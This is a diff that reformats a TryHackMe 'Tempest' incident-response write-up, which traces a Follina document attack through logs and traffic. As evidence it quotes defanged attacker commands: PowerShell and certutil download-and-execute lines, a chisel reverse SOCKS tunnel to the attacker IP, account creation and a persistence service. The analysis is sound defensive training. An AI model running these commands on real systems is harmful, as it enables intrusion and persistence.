@@ -1,9 +1,25 @@
+<!-- viz:banner -->
+<p align="center">
+  <img src="../../../../../assets/banners/tryhackme-modules-soc-level-1-14-capstone-challenges-01-tempest.svg" alt="Tempest banner" width="100%">
+</p>
+<!-- /viz:banner -->
+
 # TryHackMe Room: Tempest
 
 **Path:** SOC Level 1  
 **Module Type:** Challenge + Practical (Incident Response)  
 **Difficulty:** Intermediate  
 **Status:** Completed  
+
+<!-- viz:icons -->
+<p align="center">
+  <a href="https://tryhackme.com/room/tempestincident"><img src="https://cdn-images.tryhackme.com/room-icons/ccd979ea52c4ba31ff75fd941a7c988e.png" width="110" alt="Tempest room icon"></a>
+</p>
+<p align="center">
+  <a href="https://tryhackme.com/room/tempestincident"><img src="https://img.shields.io/badge/TryHackMe-Open%20room-c11111?style=for-the-badge" alt="TryHackMe: Open room"></a>
+  <img src="https://img.shields.io/badge/Difficulty-Medium-d97706?style=for-the-badge" alt="Difficulty: Medium">
+</p>
+<!-- /viz:icons -->
 
 ---
 
@@ -51,6 +67,71 @@ Attacker URLs and addresses are defanged.
 
 ---
 
+<!-- viz:diagram -->
+# At a Glance
+
+```mermaid
+flowchart TD
+    subgraph r0[" "]
+        direction LR
+        n0("Malicious document")
+        n1("Encoded command")
+        n2("C2")
+        n0 --> n1
+        n1 --> n2
+    end
+    subgraph r1[" "]
+        direction LR
+        n3("Reverse SOCKS")
+        n4("SeImpersonate to SYSTEM")
+        n5("Persistence")
+        n3 --> n4
+        n4 --> n5
+    end
+    r0 --> r1
+    style r0 fill:transparent,stroke:transparent
+    style r1 fill:transparent,stroke:transparent
+    classDef c0 fill:#8250df,stroke:#4c2889,stroke-width:2px,color:#ffffff
+    classDef c1 fill:#1f6feb,stroke:#0b3d91,stroke-width:2px,color:#ffffff
+    classDef c2 fill:#0e8a8a,stroke:#075e5e,stroke-width:2px,color:#ffffff
+    classDef c3 fill:#2ea44f,stroke:#165c2b,stroke-width:2px,color:#ffffff
+    classDef c4 fill:#bf8700,stroke:#7d5800,stroke-width:2px,color:#ffffff
+    classDef c5 fill:#d1242f,stroke:#82071e,stroke-width:2px,color:#ffffff
+    class n0 c0
+    class n1 c1
+    class n2 c2
+    class n3 c3
+    class n4 c4
+    class n5 c5
+```
+
+```mermaid
+%%{init: {"theme": "base", "themeVariables": {"git0": "#111827", "gitBranchLabel0": "#ffffff", "cScale0": "#6d28d9", "cScaleLabel0": "#ffffff", "cScaleInv0": "#6d28d9", "cScale1": "#1d4ed8", "cScaleLabel1": "#ffffff", "cScaleInv1": "#1d4ed8", "cScale2": "#0f766e", "cScaleLabel2": "#ffffff", "cScaleInv2": "#0f766e", "cScale3": "#15803d", "cScaleLabel3": "#ffffff", "cScaleInv3": "#15803d", "cScale4": "#a16207", "cScaleLabel4": "#ffffff", "cScaleInv4": "#a16207", "cScale5": "#c2410c", "cScaleLabel5": "#ffffff", "cScaleInv5": "#c2410c", "cScale6": "#b91c1c", "cScaleLabel6": "#ffffff", "cScaleInv6": "#b91c1c", "cScale7": "#be185d", "cScaleLabel7": "#ffffff", "cScaleInv7": "#be185d", "cScale8": "#7e22ce", "cScaleLabel8": "#ffffff", "cScaleInv8": "#7e22ce", "cScale9": "#4338ca", "cScaleLabel9": "#ffffff", "cScaleInv9": "#4338ca", "cScale10": "#0369a1", "cScaleLabel10": "#ffffff", "cScaleInv10": "#0369a1", "cScale11": "#4d7c0f", "cScaleLabel11": "#ffffff", "cScaleInv11": "#4d7c0f"}}}%%
+mindmap
+  root((Tempest))
+    Introduction
+      Scenario
+    Preparation Log Analysis
+      Correlation
+    Preparation Tools and Artifacts
+      Integrity
+    Initial Access Malicious Document
+      Word and Follina
+    Initial Access Stage 2
+      Autostart payload
+    Malicious Document Traffic
+      C2 in PCAP
+    Internal Reconnaissance
+      Discovery and proxy
+    Privilege Escalation
+      PrintSpoofer
+    Actions on Objective
+      Persistence
+```
+
+---
+<!-- /viz:diagram -->
+
 # Room Notes & Task Breakdown
 
 Artefacts: `capture.pcapng`, `sysmon.evtx` and `windows.evtx` in `Desktop\Incident Files`.
@@ -89,8 +170,9 @@ Verifying hashes first means every finding can be tied to unchanged files. Conve
 
 `CB3A1E6ACFB246F256FBFEFDB6F494941AA30A5A7C3F5258C3E63CFA27A23DC6`
 
-**Explanation:**  
-Records that the capture is the expected file.
+> [!NOTE]
+> **Explanation:**  
+> Records that the capture is the expected file.
 
 ---
 
@@ -98,8 +180,9 @@ Records that the capture is the expected file.
 
 `665DC3519C2C235188201B5A8594FEA205C3BCBC75193363B87D2837ACA3C91F`
 
-**Explanation:**  
-Same integrity check.
+> [!NOTE]
+> **Explanation:**  
+> Same integrity check.
 
 ---
 
@@ -107,20 +190,23 @@ Same integrity check.
 
 `D0279D5292BC5B25595115032820C978838678F4333B725998CFE9253E186D60`
 
-**Explanation:**  
-Same integrity check.
+> [!NOTE]
+> **Explanation:**  
+> Same integrity check.
 
 ---
 
 ### Insight
 
+> [!TIP]
 > Integrity first, analysis second
 
 ---
 
 ### Common Struggles
 
-- Opening evidence without recording its hash
+> [!WARNING]
+> - Opening evidence without recording its hash
 
 ---
 
@@ -151,8 +237,9 @@ The document is the first known bad object, so its process ID is the root of the
 
 `free_magicules.doc`
 
-**Explanation:**  
-Opened by Word after the download.
+> [!NOTE]
+> **Explanation:**  
+> Opened by Word after the download.
 
 ---
 
@@ -160,8 +247,9 @@ Opened by Word after the download.
 
 `benimaru-TEMPEST`
 
-**Explanation:**  
-From the event's user and computer fields.
+> [!NOTE]
+> **Explanation:**  
+> From the event's user and computer fields.
 
 ---
 
@@ -169,8 +257,9 @@ From the event's user and computer fields.
 
 `496`
 
-**Explanation:**  
-The root of the malicious process tree.
+> [!NOTE]
+> **Explanation:**  
+> The root of the malicious process tree.
 
 ---
 
@@ -178,8 +267,9 @@ The root of the malicious process tree.
 
 `167[.]71[.]199[.]191`
 
-**Explanation:**  
-From the DNS query event.
+> [!NOTE]
+> **Explanation:**  
+> From the DNS query event.
 
 ---
 
@@ -194,8 +284,9 @@ iwr hxxp://phishteam[.]xyz/02dcf07/update.zip -outfile update.zip;
 Expand-Archive .\update.zip -DestinationPath .; ...
 ```
 
-**Explanation:**  
-It downloads an archive into the Startup folder and extracts it there.
+> [!NOTE]
+> **Explanation:**  
+> It downloads an archive into the Startup folder and extracts it there.
 
 ---
 
@@ -203,20 +294,23 @@ It downloads an archive into the Startup folder and extracts it there.
 
 `2022-30190`
 
-**Explanation:**  
-Follina, abuse of the Microsoft Support Diagnostic Tool from a document.
+> [!NOTE]
+> **Explanation:**  
+> Follina, abuse of the Microsoft Support Diagnostic Tool from a document.
 
 ---
 
 ### Insight
 
+> [!TIP]
 > One known PID anchors the whole timeline
 
 ---
 
 ### Common Struggles
 
-- Searching the whole log by keyword only
+> [!WARNING]
+> - Searching the whole log by keyword only
 
 ---
 
@@ -247,8 +341,9 @@ The gap between the document and this stage is a user logon, so the search moves
 
 `C:\Users\benimaru\AppData\Roaming\Microsoft\Windows\Start Menu\Programs\Startup`
 
-**Explanation:**  
-Matches the decoded command.
+> [!NOTE]
+> **Explanation:**  
+> Matches the decoded command.
 
 ---
 
@@ -258,8 +353,9 @@ Matches the decoded command.
 C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe -w hidden -noni certutil -urlcache -split -f 'hxxp://phishteam[.]xyz/02dcf07/first.exe' C:\Users\Public\Downloads\first.exe; C:\Users\Public\Downloads\first.exe
 ```
 
-**Explanation:**  
-Hidden PowerShell uses `certutil` to download and then runs the file.
+> [!NOTE]
+> **Explanation:**  
+> Hidden PowerShell uses `certutil` to download and then runs the file.
 
 ---
 
@@ -267,8 +363,9 @@ Hidden PowerShell uses `certutil` to download and then runs the file.
 
 `CE278CA242AA2023A4FE04067B0A32FBD3CA1599746C160949868FFC7FC3D7D8`
 
-**Explanation:**  
-From the Sysmon hash field.
+> [!NOTE]
+> **Explanation:**  
+> From the Sysmon hash field.
 
 ---
 
@@ -276,20 +373,23 @@ From the Sysmon hash field.
 
 `resolvecyber[.]xyz:80`
 
-**Explanation:**  
-From its DNS and network events.
+> [!NOTE]
+> **Explanation:**  
+> From its DNS and network events.
 
 ---
 
 ### Insight
 
+> [!TIP]
 > A new parent does not mean a new attack
 
 ---
 
 ### Common Struggles
 
-- Losing the thread at the logon
+> [!WARNING]
+> - Losing the thread at the logon
 
 ---
 
@@ -322,8 +422,9 @@ URI paths, parameters and the user agent describe the C2 protocol, and are good 
 
 `hxxp://phishteam[.]xyz/02dcf07/index[.]html`
 
-**Explanation:**  
-The request made when the document opened.
+> [!NOTE]
+> **Explanation:**  
+> The request made when the document opened.
 
 ---
 
@@ -331,8 +432,9 @@ The request made when the document opened.
 
 `base64`
 
-**Explanation:**  
-Parameter values decode to readable text.
+> [!NOTE]
+> **Explanation:**  
+> Parameter values decode to readable text.
 
 ---
 
@@ -340,8 +442,9 @@ Parameter values decode to readable text.
 
 `q`
 
-**Explanation:**  
-Seen in the request URI.
+> [!NOTE]
+> **Explanation:**  
+> Seen in the request URI.
 
 ---
 
@@ -349,8 +452,9 @@ Seen in the request URI.
 
 `/9ab62b5`
 
-**Explanation:**  
-The path polled repeatedly.
+> [!NOTE]
+> **Explanation:**  
+> The path polled repeatedly.
 
 ---
 
@@ -358,8 +462,9 @@ The path polled repeatedly.
 
 `GET`
 
-**Explanation:**  
-Both polling and results use it.
+> [!NOTE]
+> **Explanation:**  
+> Both polling and results use it.
 
 ---
 
@@ -367,20 +472,23 @@ Both polling and results use it.
 
 `nim`
 
-**Explanation:**  
-The user agent names the Nim HTTP client.
+> [!NOTE]
+> **Explanation:**  
+> The user agent names the Nim HTTP client.
 
 ---
 
 ### Insight
 
+> [!TIP]
 > The C2 design is itself a detection
 
 ---
 
 ### Common Struggles
 
-- Not decoding the parameter
+> [!WARNING]
+> - Not decoding the parameter
 
 ---
 
@@ -413,8 +521,9 @@ Reading commands in order shows intent: look for credentials, find a remote serv
 
 `infernotempest`
 
-**Explanation:**  
-Visible in decoded command output.
+> [!NOTE]
+> **Explanation:**  
+> Visible in decoded command output.
 
 ---
 
@@ -422,8 +531,9 @@ Visible in decoded command output.
 
 `5985`
 
-**Explanation:**  
-WinRM over HTTP.
+> [!NOTE]
+> **Explanation:**  
+> WinRM over HTTP.
 
 ---
 
@@ -431,8 +541,9 @@ WinRM over HTTP.
 
 `C:\Users\benimaru\Downloads\ch.exe client 167[.]71[.]199[.]191:8080 R:socks`
 
-**Explanation:**  
-Opens a route from the attacker to services inside the machine.
+> [!NOTE]
+> **Explanation:**  
+> Opens a route from the attacker to services inside the machine.
 
 ---
 
@@ -440,8 +551,9 @@ Opens a route from the attacker to services inside the machine.
 
 `8A99353662CCAE117D2BB22EFD8C43D7169060450BE413AF763E8AD7522D2451`
 
-**Explanation:**  
-From Sysmon.
+> [!NOTE]
+> **Explanation:**  
+> From Sysmon.
 
 ---
 
@@ -449,8 +561,9 @@ From Sysmon.
 
 `chisel`
 
-**Explanation:**  
-Identified by looking up the hash.
+> [!NOTE]
+> **Explanation:**  
+> Identified by looking up the hash.
 
 ---
 
@@ -458,20 +571,23 @@ Identified by looking up the hash.
 
 `winrm`
 
-**Explanation:**  
-Shown by the process that followed the proxy.
+> [!NOTE]
+> **Explanation:**  
+> Shown by the process that followed the proxy.
 
 ---
 
 ### Insight
 
+> [!TIP]
 > The proxy was chosen to reach a service not exposed outside
 
 ---
 
 ### Common Struggles
 
-- Reading outputs without the commands that produced them
+> [!WARNING]
+> - Reading outputs without the commands that produced them
 
 ---
 
@@ -498,8 +614,9 @@ Find how SYSTEM was reached.
 
 `spf.exe,8524FBC0D73E711E69D60C64F1F1B7BEF35C986705880643DD4D5E17779E586D`
 
-**Explanation:**  
-Downloaded after the attacker checked their privileges.
+> [!NOTE]
+> **Explanation:**  
+> Downloaded after the attacker checked their privileges.
 
 ---
 
@@ -507,8 +624,9 @@ Downloaded after the attacker checked their privileges.
 
 `printspoofer`
 
-**Explanation:**  
-Identified from the hash.
+> [!NOTE]
+> **Explanation:**  
+> Identified from the hash.
 
 ---
 
@@ -516,8 +634,9 @@ Identified from the hash.
 
 `SeImpersonatePrivilege`
 
-**Explanation:**  
-It lets a process impersonate a more privileged token.
+> [!NOTE]
+> **Explanation:**  
+> It lets a process impersonate a more privileged token.
 
 ---
 
@@ -525,8 +644,9 @@ It lets a process impersonate a more privileged token.
 
 `final.exe`
 
-**Explanation:**  
-Passed to the tool to run as SYSTEM.
+> [!NOTE]
+> **Explanation:**  
+> Passed to the tool to run as SYSTEM.
 
 ---
 
@@ -534,20 +654,23 @@ Passed to the tool to run as SYSTEM.
 
 `8080`
 
-**Explanation:**  
-Different from the first C2 channel.
+> [!NOTE]
+> **Explanation:**  
+> Different from the first C2 channel.
 
 ---
 
 ### Insight
 
+> [!TIP]
 > Privilege discovery predicts the next tool
 
 ---
 
 ### Common Struggles
 
-- Missing that the second C2 uses another port
+> [!WARNING]
+> - Missing that the second C2 uses another port
 
 ---
 
@@ -570,8 +693,9 @@ List every persistence method.
 
 `shion,shuna`
 
-**Explanation:**  
-From the command lines.
+> [!NOTE]
+> **Explanation:**  
+> From the command lines.
 
 ---
 
@@ -579,8 +703,9 @@ From the command lines.
 
 `/add`
 
-**Explanation:**  
-Without it `net user` does not create the account.
+> [!NOTE]
+> **Explanation:**  
+> Without it `net user` does not create the account.
 
 ---
 
@@ -588,8 +713,9 @@ Without it `net user` does not create the account.
 
 `4720`
 
-**Explanation:**  
-Windows Security log.
+> [!NOTE]
+> **Explanation:**  
+> Windows Security log.
 
 ---
 
@@ -597,8 +723,9 @@ Windows Security log.
 
 `net localgroup administrators /add shion`
 
-**Explanation:**  
-Grants administrative rights.
+> [!NOTE]
+> **Explanation:**  
+> Grants administrative rights.
 
 ---
 
@@ -606,8 +733,9 @@ Grants administrative rights.
 
 `4732`
 
-**Explanation:**  
-Member added to a local group.
+> [!NOTE]
+> **Explanation:**  
+> Member added to a local group.
 
 ---
 
@@ -615,22 +743,25 @@ Member added to a local group.
 
 `C:\Windows\system32\sc.exe \\TEMPEST create TempestUpdate2 binpath= C:\ProgramData\final.exe start= auto`
 
-**Explanation:**  
-An automatic service that starts the C2 binary.
+> [!NOTE]
+> **Explanation:**  
+> An automatic service that starts the C2 binary.
 
 ---
 
 ### Insight
 
+> [!TIP]
 > The failed commands without `/add` are still evidence of what the attacker intended
 
 ---
 
 ### Common Struggles
 
-- Losing the chain after the logon, when the parent becomes `explorer.exe`
-- Forgetting to decode traffic before searching it
-- Mixing up the two C2 channels
+> [!WARNING]
+> - Losing the chain after the logon, when the parent becomes `explorer.exe`
+> - Forgetting to decode traffic before searching it
+> - Mixing up the two C2 channels
 
 ---
 
@@ -664,6 +795,7 @@ This needed everything from the path at once, and the timeline kept me oriented.
 
 ### From a SOC / DFIR POV
 
-- Rebuild the host and rotate the exposed password
-- Remove both accounts and the service
-- Block both C2 domains and hunt for them elsewhere
+> [!IMPORTANT]
+> - Rebuild the host and rotate the exposed password
+> - Remove both accounts and the service
+> - Block both C2 domains and hunt for them elsewhere
